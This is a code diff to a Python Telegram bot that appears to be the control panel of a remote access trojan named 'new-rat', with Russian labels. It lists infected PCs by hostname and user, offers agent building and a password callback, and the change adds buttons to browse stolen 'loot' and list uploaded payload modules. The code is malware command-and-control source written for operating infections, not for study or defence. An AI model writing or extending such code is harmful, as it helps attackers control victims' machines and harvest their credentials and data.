@@ -70,11 +70,11 @@ class Bot:
     # ---------- клавиатуры ----------
 
     def menu(self) -> InlineKeyboardMarkup:
-        return InlineKeyboardMarkup(inline_keyboard=[[
-            btn("🖥 Список ПК", "list:0"),
-            btn("📦 Собрать агент", "build"),
-            btn("📊 Статус", "status_cb"),
-        ]])
+        return InlineKeyboardMarkup(inline_keyboard=[
+            [btn("🖥 Список ПК", "list:0"), btn("📊 Статус", "status_cb")],
+            [btn("📦 Собрать агент", "build"), btn("🗃 Добыча", "loot_all")],
+            [btn("🧩 Модули", "mods_all")],
+        ])
 
     def agents_kb(self, rows, page: int, total: int) -> InlineKeyboardMarkup:
         kb = [[btn(f"{mark(r['last_seen'])} {short(r['hostname'])} · {short(r['username'], 18)} · {r['id']}", f"pc:{r['id']}")]
@@ -331,6 +331,18 @@ class Bot:
         total = await store.count_agents()
         online = sum(1 for a in await store.list_agents(200) if store.is_online(a["last_seen"]))
         await msg.answer(f"🐀 <b>new-rat</b>\n🟢 {online} / {total} ПК", reply_markup=self.menu())
+
+    async def cb_loot_all(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        rows = await store.loot(None, 20)
+        text = "\n".join(f"{html.escape(r['kind'])}: {html.escape(r['summary'])}" for r in rows) or "пусто"
+        await self.say(cq, "<b>Добыча</b>\n" + text[:3800])
+
+    async def cb_mods_all(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        rows = await modules.list_modules()
+        text = "\n".join(f"<code>{r['module_id']}</code> {html.escape(r['name'])} [{r['kind']}]" for r in rows[:20]) or "модулей нет"
+        await self.say(cq, "<b>Модули</b>\n" + text + "\n\n/module <имя> [ver] [kind] + файл")
 
     async def cb_status(self, cq: CallbackQuery) -> None:
         await cq.answer()
@@ -1030,6 +1042,8 @@ def build_router(bot: Bot) -> Router:
     r.callback_query(F.data.startswith("list:"))(bot.cb_list)
     r.callback_query(F.data == "build")(bot.cb_build)
     r.callback_query(F.data == "status_cb")(bot.cb_status)
+    r.callback_query(F.data == "loot_all")(bot.cb_loot_all)
+    r.callback_query(F.data == "mods_all")(bot.cb_mods_all)
     r.callback_query(F.data.startswith("pc:"))(bot.cb_pc)
     r.callback_query(F.data.startswith("info:"))(bot.cb_info)
     r.callback_query(F.data.startswith("pwd:"))(bot.cb_pwd)
